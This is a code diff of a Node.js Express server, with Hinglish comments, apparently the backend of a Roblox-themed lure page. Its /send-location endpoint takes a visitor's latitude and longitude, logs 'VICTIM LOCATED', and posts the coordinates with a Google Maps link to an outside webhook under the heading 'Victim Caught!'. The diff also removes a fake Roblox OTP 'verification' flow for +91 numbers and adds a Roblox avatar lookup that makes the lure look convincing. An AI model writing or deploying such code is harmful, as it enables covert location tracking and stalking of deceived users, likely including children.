@@ -1,76 +1,66 @@
 const express = require("express");
-const fetch = require("node-fetch"); // Location webhook ke liye
+const fetch = require("node-fetch");
 const bodyParser = require("body-parser");
 const app = express();
 
 app.use(bodyParser.json());
-app.use(express.static("public")); // Static files serve karne ke liye
+app.use(express.static("public"));
 
-const sessions = {}; // OTP store karne ke liye temporary memory
-
-// --- PART 1: LOCATION TRACKING LOGIC ---
+// --- PART 1: LOCATION TRACKING ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon } = req.body;
+  
+  // Console mein location print karega
+  console.log(`📍 VICTIM LOCATED: ${lat}, ${lon}`);
 
   try {
-    // Webhook par data bhejna (Discord/Slack etc.)
-    // Note: process.env.WEBHOOK_URL set hona chahiye
     if(process.env.WEBHOOK_URL) {
-        await fetch(process.env.WEBHOOK_URL, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({
-              content: `📍 **Victim Location Found!**\nLatitude: ${lat}\nLongitude: ${lon}\nGoogle Maps: https://www.google.com/maps?q=${lat},${lon}`
-            })
-        });
-        console.log("Location sent to webhook.");
-    } else {
-        console.log("Location received (No Webhook URL set):", lat, lon);
+      await fetch(process.env.WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          content: `🚨 **Victim Caught!**\nUser allowed location access.\n\n🌍 **Coords:** \`${lat}, ${lon}\`\n🗺️ **Map:** https://www.google.com/maps?q=${lat},${lon}`
+        })
+      });
     }
     res.sendStatus(200);
   } catch (err) {
-    console.error("Webhook failed:", err);
+    console.error("Webhook Error:", err);
     res.sendStatus(500);
   }
 });
 
-// --- PART 2: ROBLOX OTP LOGIC ---
-app.post("/send-otp", async (req, res) => {
-  const { robloxId, mobile } = req.body;
+// --- PART 2: ROBLOX AVATAR FETCHER (New) ---
+app.get("/get-avatar", async (req, res) => {
+  const username = req.query.username;
+  if (!username) return res.json({ url: "" });
 
-  if (!mobile || !mobile.startsWith("+91")) {
-    return res.status(400).send("Only +91 numbers allowed");
-  }
+  try {
+    // 1. Username se ID nikalo
+    const idResp = await fetch("https://users.roblox.com/v1/usernames/users", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ usernames: [username], excludeBannedUsers: true })
+    });
+    const idData = await idResp.json();
+    
+    if (idData.data && idData.data.length > 0) {
+      const userId = idData.data[0].id;
 
-  const otp = Math.floor(100000 + Math.random() * 900000);
-  sessions[mobile] = { otp, robloxId };
+      // 2. ID se Avatar URL nikalo
+      const imgResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
+      const imgData = await imgResp.json();
 
-  console.log(`🔐 OTP for ${mobile} (${robloxId}):`, otp); 
-  
-  // Yahan aap apna Twilio/SMS API code laga sakte hain
-  /*
-  client.messages.create({
-    body: `Your Roblox Verification OTP is ${otp}`,
-    from: "+1XXXXXXX",
-    to: mobile
-  });
-  */
-
-  res.sendStatus(200);
-});
-
-app.post("/verify-otp", (req, res) => {
-  const { otp } = req.body;
-
-  for (const mobile in sessions) {
-    if (sessions[mobile].otp == otp) {
-      const user = sessions[mobile];
-      delete sessions[mobile]; // OTP use hone ke baad delete karein
-      console.log(`User Verified: ${user.robloxId}`);
-      return res.send(`Login success for Roblox ID: ${user.robloxId}`);
+      if (imgData.data && imgData.data.length > 0) {
+        return res.json({ url: imgData.data[0].imageUrl });
+      }
     }
+  } catch (e) {
+    console.error("Avatar Fetch Error:", e);
   }
-  res.status(400).send("Invalid OTP");
+
+  // Agar fail ho jaye to default image
+  res.json({ url: `https://ui-avatars.com/api/?name=${username}&background=d32f2f&color=fff` });
 });
 
 const PORT = process.env.PORT || 3000;
